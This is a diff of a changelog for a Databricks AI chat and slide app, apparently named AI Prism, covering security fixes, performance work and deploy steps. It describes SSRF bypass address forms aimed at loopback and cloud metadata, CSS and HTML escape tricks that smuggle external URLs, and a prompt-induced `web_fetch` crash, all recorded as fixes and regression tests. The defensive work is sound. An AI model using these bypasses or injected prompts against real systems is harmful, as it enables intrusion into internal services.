+- **Camadas adicionais**: imagem externa vira um marcador com o host (sem "carregar mesmo assim"); o sanitizador de decks roda ao salvar e ao ler, inclusive em cópias de conversas; `web_fetch` só abre URL digitada pelo usuário ou listada por `web_search`/`web_fetch`; o importador de design system avisa sobre referências externas removidas; imagens e exportações são servidas com CSP de sandbox e `nosniff`, com `attachment` em downloads, exportações e imagens armazenadas que não são raster (como SVG); uma imagem raster (PNG, JPEG...) continua inline para `<img>`.
+- **Logs**: `egress_blocked` (servidor) e `csp_violation` (navegador) registram a tentativa. Valores que carregam URL nunca mantêm caminho nem query: `egress_blocked.hosts` guarda nomes de host, e `csp_violation.blocked` guarda uma origem (esquema, host e porta não padrão) ou uma palavra-chave da CSP como `inline`, `eval`, `data`, `blob`; o valor é cortado em 120 caracteres, então uma origem muito longa pode ser truncada, sem marcador. Campos: `egress_blocked` tem `surface`, `kind`, `hosts`, `count`, `route` e `truncated` só quando verdadeiro; `csp_violation` tem `directive`, `blocked`, `disposition` e `document` só para um frame `about:srcdoc` ou `about:blank`; o logger acrescenta `request_id`, `user_hash` e `route`. Veja `docs/operations.md` §6.17.
+- **Resíduo conhecido**: WebRTC a partir de script inline em frames isolados continua possível (a navegação do frame é bloqueada por `frame-src`). Para os argumentos de ferramentas, mantenha restritiva a política de rede serverless, desative as ferramentas MCP externas que escrevem ou publicam e não são necessárias, e lembre que a consulta da busca web vai ao provedor escolhido.
+- **O CSS de um modelo de slide não faz o navegador buscar URLs externas.** A superfície que um exemplo do design system
+  passa ao slide só aceita valores simples, funções conhecidas (`var`, `calc`, cores, gradientes) e URLs `data:`; `url()`
+  escrito com escapes CSS (`u\72l(`), `image-set()`, `src()`, `expression()` e afins são descartados.
+- **Um slide não consegue pedir uma imagem externa por uma variável CSS.** A superfície copiada de um exemplo só pode
+  usar `var()` com os nomes que o próprio design system define; uma propriedade personalizada (`--x`) cujo valor busca uma
+  URL que não é `data:` é removida do slide, do CSS do design system e dos atributos `style`, em qualquer forma HTML (com aspas, sem aspas, em qualquer caixa; nomes e valores lidos com os
+  escapes CSS decodificados); e os documentos de slide da versão 2 (visualização, edição e construção ao vivo) só aceitam imagens,
+  fontes e mídia `data:`, sem conexões.
+- **Referências de caractere HTML não escondem uma URL externa.** Os atributos `style` são decodificados com a tabela
+  completa do HTML5 (nomes como `&lpar;` e `&colon;`, as formas antigas sem ponto e vírgula e as numéricas), e uma
+  propriedade personalizada que ainda guarda uma referência não decodificada é removida.
+- **Caracteres de controle e referências que não decodificam derrubam o atributo `style` inteiro.** Nada é trocado e
+  restaurado depois: um atributo `style` com caractere de controle C0 (cru, como `&#1;` ou como escape CSS `\1`) ou com
+  uma referência de caractere que não decodifica é removido por completo, e um bloco `<style>` com caractere de controle
+  perde todo o seu CSS. Estilos normais (tabulação, quebras de linha, `&quot;`, `&amp;`) ficam idênticos.
+- **Escapes CSS seguem o limite da especificação.** Um escape tem no máximo 6 dígitos hexadecimais; `\000000a` é o
+  caractere nulo seguido de um `a` literal e também derruba o atributo `style` ou esvazia o bloco `<style>`. O CSS
+  gerado dos tokens do design system (inclusive o `@font-face`) passa pela mesma proteção por inteiro.
+- **Web fetch não derruba mais o processo numa falha síncrona de conexão**: o lookup de DNS fixado do
+  `web_fetch` (`server/web.js`, `pinnedLookup`) respondia dentro da própria chamada. Quando o `connect()`
+  falhava na hora (EHOSTUNREACH/ENETUNREACH, por exemplo um host só com IPv6 num container sem rota IPv6),
+  o socket emitia `'error'` antes de o `http` registrar o listener e o Node encerrava. Um `web_fetch`
+  induzido por prompt bastava para tirar o app do ar. Agora a resposta vem no tick seguinte e a requisição
+  é rejeitada normalmente.
+- **Mais prefixos IPv6 de túnel/tradução bloqueados** (`blockedAddressReason`, `server/a2aGuard.js`):
+  6to4 `2002::/16` e SIIT `::ffff:0:0/96` têm o IPv4 embutido decodificado e classificado como na forma
+  `::ffff:` (por exemplo `2002:7f00:1::` → loopback, `2002:a9fe:a9fe::1` → metadata); Teredo `2001::/32`
+  e NAT64 de uso local `64:ff9b:1::/48` são recusados. Vale para o `web_fetch` e para o guard de A2A.
+- **Nome de conexão MCP não altera mais a URL do gateway**: `externalMcpUrl` (`server/externalMcp.js`)
+  codifica o nome como um único segmento, e `POST`/`DELETE /api/mcp/connections/:name` (e `/probe`)
+  respondem 400 `invalid_connection_name` a nomes com `/`, `\`, `?`, `#`, `%`, espaços ou só pontos.
+  Os nomes existentes (`catálogo.schema.serviço` e nomes antigos de uma parte) seguem iguais.
+- **web_fetch: regression tests for the mapped-IPv6 SSRF bypass**: `server/web.test.js` now covers
+  every form a customer report used to reach loopback or cloud metadata. These are mapped IPv4 in
+  dotted and hex form (`[::ffff:127.0.0.1]` → `[::ffff:7f00:1]`, `[::ffff:a9fe:a9fe]`),
+  IPv4-compatible, NAT64, decimal/octal/hex IPv4 hosts, `localhost`, DNS answers that resolve to a
+  mapped address, and a redirect from a public host to a private one. Each case asserts the request
+  is refused before any socket opens. Since PR #53, main sends `web_fetch` through
+  `blockedAddressReason` (a2aGuard.js), which blocks all of them. Releases v1.2.0–v1.4.0 still have
+  the old dotted-only check, so the fix ships with the next release.
+- **Logos e ativos de um design system só mudam para quem pode editá-lo.** Cada rota de escrita de ativos e marcas de logo
+  (`PATCH /api/deck-templates/:id/logos`, `PATCH /api/deck-templates/:id`, `DELETE /api/deck-templates/:id`) confere o
+  dono no servidor e responde 403 para qualquer outra pessoa, sem alterar a linha; a regra existente segue valendo: o dono
+  edita o próprio design system e, num design system global, quem é administrador do app também. Quem não pode editar vê
+  os logos somente leitura, sem os controles de marcar, variante, rótulo e desmarcar. Testes de rota cobrem dono 200 e
+  não dono 403 (inclusive o id do design system de outra pessoa).
+- **Endurecimento dos projetos antes de qualquer compartilhamento de chats e artefatos (D84; migração
+  `0020_sharing_hardening`).** Adicionar um membro a um projeto desclassifica, para ele, os dados que outro
+  membro buscou com o próprio token (o Unity Catalog só audita a consulta da primeira pessoa). Agora: mover uma
+  conversa para um projeto lista antes as fontes de dados que ela contém (`GET /api/shares/preview`: tipos,
+  nomes e contagens, nunca linhas) e exige a confirmação "Entendo que todos do projeto verão esses dados"
+  (409 `acknowledgment_required` sem `acknowledge: true`); os resultados brutos das ferramentas
+  (`arguments` e `result`) só voltam para quem executou o turno, a menos que o admin ative
+  `sharing.sharedToolPayloads = 'all'`; a conversa Genie passa a ser por (sessão, space, usuário), então o
+  turno de um membro nunca continua a conversa Genie de outro com o próprio token (uma linha antiga é do
+  criador da conversa); o principal de um membro é validado no SCIM com o token de quem adiciona (400
+  `invalid_recipient`; SCIM fora do ar = 503 `scim_unavailable`, falha fechada; token sem permissão para
+  filtrar o SCIM = aceito como "não verificado"); adicionar, alterar e remover membro e mover ou desanexar uma
+  conversa gravam `project.member_add|member_role|member_remove|session_attach|session_detach` em
+  `admin_audit` (sem e-mail nem conteúdo); e a chave `app_settings['sharing']` (`PUT /api/admin/settings`,
+  `{ sharing: { projects: 'off' } }`) recusa novos membros e novas conversas em projetos com 403
+  `sharing_disabled`, sem tirar quem já está. Revisão r1: o mesmo
+  critério "só o autor" vale para a View e o contexto do MCP Apps (403 `payload_author_only`), para o recap enviado
+  ao modelo (sempre emitido: "executado por outro participante") e para a compactação (resumo de conversa
+  compartilhada não leva argumentos nem resultados); a política de auditoria (`aipa_project_audit_insert`) só aceita
+  `project:<id>` de um projeto de que quem grava é membro, com `details` de até 2 KB; a validação do SCIM repete a
+  consulta exata com o service principal do app quando o token do usuário é negado; a divulgação conta todas as
+  variantes de uma resposta; um resumo de compactação feito quando a conversa ainda era pessoal (leva os resultados brutos do dono) deixa de ser lido, como divisor ou no replay do modelo, assim que a conversa entra num projeto (`chat_compactions.payload_free`; a próxima compactação é sem payload); e `app_settings['sharing']` ganha `allowCopy` (padrão ligado). Modelo de ameaças (TB9)
+  atualizado em EN, pt-BR e es.
+- **Cada exclusão de artefato grava `artifact.delete` em `admin_audit` por um trigger do banco**, na mesma transação, sem
+  título nem e-mail: a linha só existe se a exclusão aconteceu, e o papel do app não consegue gravá-la por conta própria
+  (a política de INSERT só admite a linha vinda de dentro do trigger). O ator é sempre derivado de `app.user_email` pelo banco (hash sem chave); nenhum valor enviado pelo chamador chega à auditoria. A migração `0026_artifact_audit` também adiciona
+  `aips_session_owner_delete` e a trava restritiva `aips_owner_delete_gate` (só o criador do chat apaga, mesmo com SQL do papel do app); o `down` remove tudo e não toca em dados.
 
-### Fixed
-- Em cold start, requisições simultâneas rodavam o DDL do schema cada uma na sua conexão;
-  agora todas esperam a mesma execução (`server/middleware/ensureReady.js`), e uma falha
-  ainda é tentada de novo na requisição seguinte.
-- O rótulo da ferramenta Web Fetch referenciava uma função fora de escopo (`truncate`) e
-  encerraria o turno com erro assim que a ferramenta fosse reativada (`server/turn.js`).
+### Performance
+
+- **Miniaturas em cache.** A URL leva a revisão da cabeça (imutável por um ano no navegador) e há um LRU em processo
+  (300 entradas ou 32 MB) consultado só depois da checagem de acesso: um acerto custa uma consulta de acesso, um erro custa
+  essa mais uma de conteúdo, e só o primeiro slide sai do banco.
+- **Participação em projeto como conjunto na RLS (migração `0008_project_member_set`).** As políticas
+  `aipj_*` chamavam `aip_project_rank()` (`SECURITY DEFINER`, não expansível) duas vezes por sessão de
+  projeto visível a cada consulta de mensagens, de recuperação de histórico e de busca; o custo crescia
+  linearmente com as sessões do projeto (12,6 ms de 13 ms na Q2 com 200 sessões). A nova
+  `aip_my_project_ids()` devolve os projetos de quem chama (por usuário ou por grupo) e cada teste de
+  participação vira `x = ANY ((SELECT aip_my_project_ids())::bigint[])`, um InitPlan avaliado uma vez
+  por comando. O papel (`>= 2`, `= 3`) continua em `aip_project_rank()`. Medido por contagem de
+  chamadas, não por tempo: de 600 a 9.143 chamadas por consulta (200 e 400 sessões) para 0, e o
+  conjunto é lido o mesmo número de vezes com 200 e com 400 sessões; Q2 de 5,3 para 0,5 ms. A semântica
+  é a mesma (`server/projectPolicyEquivalence.test.js`: matriz de identidades em 0007 e em 0008, em
+  toda tabela `aipj_*`); o `down` restaura as políticas da 0005 byte a byte. ADR 0016,
+  `docs/performance.md` §4.8.
+- **Template de deck sob demanda também em `/continue` e `/regenerate`**: o template selecionado
+  (payload pesado) só é lido quando o turno é sobre um deck (`caps.deck`), como já era no
+  `/api/chat`.
+- **Primeira medição real de carga e de consultas** (`docs/performance.md`, agora em inglês, com
+  `docs/pt-BR/` e `docs/es/`): estágios de 1/5/20/50 usuários com turnos de chat, numa instalação de
+  teste descartável apontada para um branch descartável do Lakebase (commit `a27c9ca`, 2026-11-19).
+  0 erros em 3.175 requisições e 304 turnos; S2 aprovado (p95 das leituras ≤ 265 ms com 20 usuários) e
+  S3 aprovado (`meta` → 1º token p95 de 1,2 s com 20 usuários, 1,6 s com 50); custo total de
+  US$ 0,089, com o delta do `usage_ledger` por estágio. `EXPLAIN (ANALYZE, BUFFERS)` de Q1–Q7 com
+  10 mil e 100 mil embeddings, e recall/latência do HNSW nos dois volumes.
+- **Lacunas registradas, sem índice novo** (planos medidos com um papel sem `BYPASSRLS`, como o do app,
+  e com `app.user_groups`): a busca semântica entre sessões (Q5, `searchSessionsByVector`) calcula a
+  distância até cada embedding do usuário (738–902 ms com 100 mil); as políticas de projeto chamam
+  `aip_project_rank()` uma vez por sessão de projeto (12,6 ms para 200 sessões, pagos pela Q2 e pela Q4 a
+  cada turno). As duas causas são a forma da consulta e da política, não falta de índice, então não há
+  migração `0008`. Os planos (reescrita da Q5 com candidatos do HNSW: 20 ms num protótipo; política por
+  projeto) e o fato de nenhuma consulta usar hoje o `idx_msg_emb_hnsw` estão na §5. O recall do HNSW é
+  medido contra uma verdade calculada fora do banco a partir dos vetores brutos (0,916 com `ef_search`
+  40 e 0,984 com 400, em 100 mil).
+- **O corte de slides com mapas faz uma passada só.** Salvar um deck com muitos mapas grandes deixou de reanalisar todas as figuras a cada mapa
+  trocado por tabela: cada figura é lida e validada no máximo uma vez, a folga de mapas do deck é usada na ordem do documento (o primeiro mapa
+  que cabe fica inteiro) e nada depois do corte é lido. Um corpo de 15 MB com 100 mapas do Brasil caiu de 6,6 s para cerca de 0,3 s.
+- **O pacote inicial não cresce com os gráficos de slide.** O resolvedor, o tema e o renderizador SVG carregam juntos, sob demanda, só
+  quando um slide tem uma figura `data-prism-chart`; o editor manual de slides passou a ser um pedaço carregado só ao editar.
 
 ### Deploy notes
+
 - As tabelas `app_budget_settings`, `app_budget_rules` e `user_budget_snapshot` deixam de ser
   usadas e **não** são apagadas no boot. Quem quiser limpar pode rodar, como dono do schema:
   `DROP TABLE IF EXISTS user_budget_snapshot, app_budget_rules, app_budget_settings;`
 - Quem tinha um fuso configurado em budgets deve definir `USAGE_TIMEZONE` no `app.yaml`.
+- O build do servidor passa a emitir `server-dist/archive-worker.mjs` (cerca de 6 MB, abaixo do limite de 10 MB por
+  arquivo do Databricks Apps). Nova dependência: `yauzl`.
+- Migração 0048: o CHECK de `project_files.name` passa a aceitar `/` (até 512 caracteres, sem `\`). O rollback
+  (down) restaura a regra plana de 255 e falha se já existirem membros de ZIP com `/` (apague-os antes).
+- `ARTIFACT_THUMBNAILS=off` desliga as miniaturas (`thumbnailUrl` vira `null`); `deck:off`, `spreadsheet:off` ou
+  `document:off` (separados por vírgula) desligam um tipo só.
+- `htmlparser2`, `dom-serializer` e `domhandler` passam a ser dependências explícitas, nas versões que o lockfile já fixava.
+- Migração 0047: cinco índices (plain CREATE INDEX, como a 0010) bloqueiam gravações por alguns segundos; aplique numa janela calma. O
+  rollback deixa a restrição de `user_notifications.kind` alargada de propósito (uma migração de volta não toca em linhas).
+- **Rollback do boot por variável**: o `app.yaml` **não** define `APPKIT_BOOT` (sem a variável, o
+  launcher sobe o AppKit) e documenta o rollback em comentário. Se o AppKit der problema, descomente as
+  linhas `APPKIT_BOOT: '0'` e faça o redeploy do **mesmo** build (sem rebuild): o launcher sobe o
+  listener Express legado (`server-dist/legacy.cjs`). Nunca use `'1'`: é o sinal interno de "não
+  escutar", e o `server-dist/index.cjs` antigo (antes do PR de release) subiria sem escutar a porta.
+- **`server-dist/` com mais arquivos**: passa de um arquivo de ~8,6 MB para ~21,2 MB em 30 arquivos
+  (nenhum acima de 9,5 MB) enquanto os dois caminhos convivem; os nomes dos chunks `appkit-*.mjs` mudam
+  a cada build. Ele só é regerado e commitado no PR de release.
+- **Desenvolvimento pede Node 22.18+**: testes, QA e `npm run dev*` importam `shared/*.ts` direto, e o
+  Node só remove os tipos sozinho a partir da 22.18 (na 22.17 falha com `ERR_UNKNOWN_FILE_EXTENSION`).
+  `engines` passa a `>=22.18.0` e o `.nvmrc` a `22.23` (a linha que a CI já usava; o E2E/Lighthouse
+  pede ≥ 22.19). O app deployado não muda: roda o bundle compilado (`server-dist/index.cjs`), e se o
+  runtime do Databricks Apps for uma 22 mais antiga o `npm install` só avisa (`EBADENGINE`).
+- O notebook instalador (`Instalar AI Prism.py`) roda o `deploy.sh` num cluster sem Node: ele
+  precisa exportar `AI_PRISM_SKIP_BUILD=1` e `AI_PRISM_SKIP_SMOKE=1` (ver
+  `docs/onboarding-deployment.md`).
+- O deploy aplica a 0003 como as anteriores (o SP age como o dono durante o hand-off). Instalações
+  anteriores à 1.4 que ainda não tiveram o histórico copiado: rodar uma vez, como o dono do banco,
+  `node scripts/migrate.mjs backfill-usage` (docs/onboarding-deployment.md). Rollback:
+  `node scripts/migrate.mjs down --to 2 --yes` desliga as políticas e mantém os dados.
+- Para usar um provedor MCP externo: registrar o servidor no Unity Gateway, restringir o serviço
+  à tool de busca, dar `EXECUTE` (+ `USE CATALOG`/`USE SCHEMA`) aos usuários e definir
+  `WEB_SEARCH_MCP_SERVICE` no `app.yaml`. Para desligar: `WEB_SEARCH_DISABLED=1` ou a política
+  `web-search` na aba Tools.
+- A migração `0005_projects` roda no boot (só DDL) e entra **depois** da 0007 já aplicada: o runner avisa
+  "out of order", o esperado. Depois do deploy, `node scripts/migrate.mjs grants` (os wrappers de deploy já
+  rodam) dá ao papel do app DML nas três tabelas novas. `project_members` tem RLS sem `FORCE` (a função de
+  pertinência, do dono da tabela, lê a tabela); o papel do app continua preso às políticas.
+- A migração `0006_user_memories` roda no boot (só DDL). Numa base que já tem a 0007 aplicada, o runner
+  avisa que a 0006 está fora de ordem e a aplica mesmo assim (esperado). Os grants da tabela nova vêm
+  dos default privileges do papel dono (`migrate.mjs grants`, que os wrappers de deploy já rodam).
+- A migração `0007_settings_audit` roda no boot (só DDL). Depois do deploy rode `node scripts/migrate.mjs grants`
+  (os wrappers de deploy já rodam) para revogar update/delete em `admin_audit`. O número 0007 deixa um
+  buraco depois da 0003 (0005/0006 reservados): o runner avisa "out of order" quando elas entrarem depois.
+- Para usar a página, o admin precisa de `SELECT` em `system.billing.usage`,
+  `system.billing.list_prices`, `system.serving.endpoint_usage` e `system.serving.served_entities`, e
+  `CAN USE` no SQL Warehouse do app (`SQL_WAREHOUSE_ID`). Ver `docs/costs-and-positioning.md`.
+- A migração 0052 cria `a2a_oauth_states` (o registro compartilhado de uso único do `state`; RLS ENABLE + FORCE, com `.down.sql`). É só DDL, idempotente.
+
+- A migração 0050 acrescenta a coluna `chat_tool_calls.agent_meta` (o aviso "Autorizar" de um agente A2A fica guardado com a chamada, para
+  continuar na conversa depois que a resposta termina). É só DDL, idempotente, com `.down.sql`.
+- Para usar agentes `oauth2-user`, configure o segredo `A2A_TOKEN_ENC_KEY` (veja `bundle/optional/a2a-token-key-secret.yml.example`) e
+  cadastre o endereço de retorno que a tela do administrador mostra no provedor de login.
+- Migração `0049_agent_share_owner_unshare`: função `aip_owner_unshare_agent_share(bigint)`
+  (SECURITY DEFINER), o guard e o trigger de auditoria de `agent_share_requests` aceitam
+  `approved -> withdrawn`, a política de auditoria admite `agent.share.unshare` e
+  `aip_run_steps_ok` aceita `activeMs`/`waitMs`. Idempotente, com `.down.sql`.
+- Nova dependência de frontend: `@xyflow/react` (só no bloco do Studio; o bundle principal não cresce).
+- Migração `0051_agent_share_notification_name`: recria `aip_admin_decide_agent_share` para gravar `agentName` na notificação da decisão (idempotente, com `.down`). Notificações antigas continuam sem nome e o sino mostra o id.
+- O padrão agora é `INTENT_ROUTER=race` com o endpoint `system.ai.openjev-qwen35-4b`; um workspace sem o
+  endpoint (404) cai para o Haiku sozinho, com uma linha de log. Para reverter, descomente `INTENT_ROUTER` com
+  o valor `haiku` no `env` do `app.yaml` e faça o redeploy do mesmo build (sem migração).
+- Sem migração. `d3-geo` (ISC) entra como dependência de execução e `mapshaper` como devDependency (só a geração). O
+  `package-lock.json` foi reescrito para apontar para `registry.npmjs.org` (os hashes `integrity` não mudaram).
+- Nova dependência de runtime `echarts@6.1.0` (com `zrender`). O `package-lock.json` aponta para `registry.npmjs.org`.
+- A migração `0035_tool_call_result_refs` adiciona uma coluna anulável a `chat_tool_calls` (sem política nova; o total continua em 173).
+  O usuário que baixa precisa de CAN USE no SQL Warehouse do app (`SQL_WAREHOUSE_ID`) e de SELECT nas tabelas da consulta.
+- O token do usuário no app (`x-forwarded-access-token`) precisa ser aceito em `POST /oidc/v1/token` com `scope=sql:restricted-query`
+  (o escopo `sql` já está em `user_api_scopes`). Isso foi medido com um token OAuth de usuário, **não** com o token de um app implantado:
+  depois do primeiro deploy, confira que a exportação não responde `503 readonly_unavailable`; o log traz `genie_readonly_exchange_failed`
+  com o status HTTP e o código OAuth, nunca o token. Se o workspace recusar a troca, a exportação completa fica indisponível e só "Abrir na Genie" é oferecido.
+- **Exportação completa da Genie sai desligada.** Nem `app.yaml` nem o bundle definem `GENIE_FULL_EXPORT`; um deploy novo não a oferece. Depois do
+  deploy final, ligue com `GENIE_FULL_EXPORT=on` e faça a verificação P1b (`docs/operations.md` §6.20): inicie uma exportação e, se ela responder
+  `503 readonly_unavailable` com a linha de log `genie_readonly_exchange_failed`, o workspace recusa a troca do token on-behalf-of por
+  `sql:restricted-query`: volte para `off` e fique com "Abrir na Genie".
+- **Para voltar ao comportamento anterior no navegador, em emergência:** `CSP_EGRESS=report` (exatamente esse valor) no `env` do `app.yaml` e redeploy do mesmo build. Isso desliga só as diretivas de saída e de script do cabeçalho aplicado; marcador, sanitizador, regra do `web_fetch` e regra do prompt continuam ligados. Qualquer outro valor mantém a CSP aplicada.
+- Se um design system perder fonte ou imagem remota depois de atualizar, leia os `csp_violation` (`disposition: enforce`) e permita a origem no cartão de admin em vez de usar o interruptor.
+- A migração 0039 só cria estrutura (DDL, idempotente); o rollback (`0039_turn_runs.down.sql`) remove as duas
+  tabelas sem afetar conversas, porque os eventos são transitórios.
+- Novas dependências de runtime: `playwright-core` 1.65.0 e `@sparticuz/chromium` (x86_64; cerca de 190 MB descompactados em `/tmp` no primeiro uso, só quando a revisão está ligada). O host define `AWS_EXECUTION_ENV` sozinho para descompactar as bibliotecas que o Apps não tem.
+- Nova variável `DECK_VISUAL_REVIEW` no `env` do `app.yaml` (`off` por padrão; `check` ou `full` para ligar). Com `off` nada é iniciado. Ver `docs/operations.md` §6.21 (en, pt-BR, es).
+- **A migração `0020` tem rollback com condição.** O `down` recoloca a chave `(session_id, space_id)` em
+  `chat_genie_conversations` e se recusa a rodar enquanto alguma conversa tiver linhas de vários usuários
+  para o mesmo space. `node scripts/migrate.mjs down --to 19 --yes` desfaz **todas** as migrações acima de 19, da
+  mais nova para a mais antiga, cada uma na própria transação (hoje `0024`, `0021` e `0020`), e as mais novas são
+  desfeitas antes de o runner chegar à `0020`: confira antes, com a consulta de só leitura do runbook, que não há
+  linhas duplicadas e, se houver, rode `node scripts/migrate.mjs dedupe-genie-conversations` (como dono, fora do
+  horário; mantém uma linha por conversa e space, a do criador primeiro, e imprime só contagens). Se o `down` parar
+  na `0020`, rode `node scripts/migrate.mjs up` para reaplicar as mais novas e recomece (`docs/operations.md`,
+  §6.4). As linhas `project.*` já gravadas em `admin_audit` ficam (a tabela é só de inclusão).
+- Migração nova `0026_artifact_audit` (só DDL). O rollback passa a incluí-la ("desfaz todas as migrações acima de N, da mais
+  nova para a mais antiga"); ver `docs/operations.md` §6.
+- **Migração `0027_shares` (DDL, sem dados).** Rollback: `node scripts/migrate.mjs down --to 26` desfaz só a 0027
+  e **apaga todos os compartilhamentos e snapshots**; `--to 19` desfaz toda migração acima de 19, da mais nova
+  para a mais antiga (ver o runbook em `docs/operations.md`).
+- Migração `0030_live_sharing` (DDL apenas). O `down` devolve as funções e o guard da 0027 e não apaga
+  dados; desligue `sharing.live` antes de reverter.
+- A migração `0042_oauth_connection` é aditiva e roda sozinha no boot. Para oferecer a conexão no futuro, veja
+  `bundle/optional/oauth-connection.yml.example` e as entradas comentadas `OAUTH_CONNECTION_CLIENT_ID`,
+  `OAUTH_CONNECTION_CLIENT_SECRET` e `AI_PRISM_TOKEN_KEYS` em `app.yaml`. Sem elas nada muda.
+- Migração `0038_artifact_lease_gate_strict`: só DDL, idempotente (substitui a função `aipv_head_before`); o `down`
+  restaura a saída da V1. Sem sonda de `ensureSchema` nesta branch.
+- **Migração `0034_user_tour`**: cria `ai_prism.user_tour` (uma linha por usuário, acesso só do
+  dono por RLS). Só DDL, idempotente. O `down` apaga a tabela e o tour volta a aparecer para todos
+  na próxima subida.
+- Sem migração: a identidade fica em `ai_prism.app_settings` (chave `ui_branding`), sob a RLS
+  existente (leitura por todo usuário autenticado, escrita só por admin), e cada alteração gera
+  `branding.update` / `branding.reset` em `admin_audit`.
 
 ## [1.4.0] - 2026-11-03
 
@@ -633,7 +3790,8 @@ Databricks AI Gateway, deployável via Asset Bundle em qualquer cloud (AWS/Azure
 - Fluidez de streaming e melhor TTFT; pooling de conexões do Lakebase; disclosure
   progressiva de capacidades para reduzir tokens.
 
-[Unreleased]: https://github.com/pedrotramos/ai-prism/compare/v1.4.0...HEAD
+[Unreleased]: https://github.com/pedrotramos/ai-prism/compare/v2.0.0...HEAD
+[2.0.0]: https://github.com/pedrotramos/ai-prism/compare/v1.4.0...v2.0.0
 [1.4.0]: https://github.com/pedrotramos/ai-prism/compare/v1.3.0...v1.4.0
 [1.3.0]: https://github.com/pedrotramos/ai-prism/compare/v1.2.1...v1.3.0
 [1.2.1]: https://github.com/pedrotramos/ai-prism/compare/v1.2.0...v1.2.1
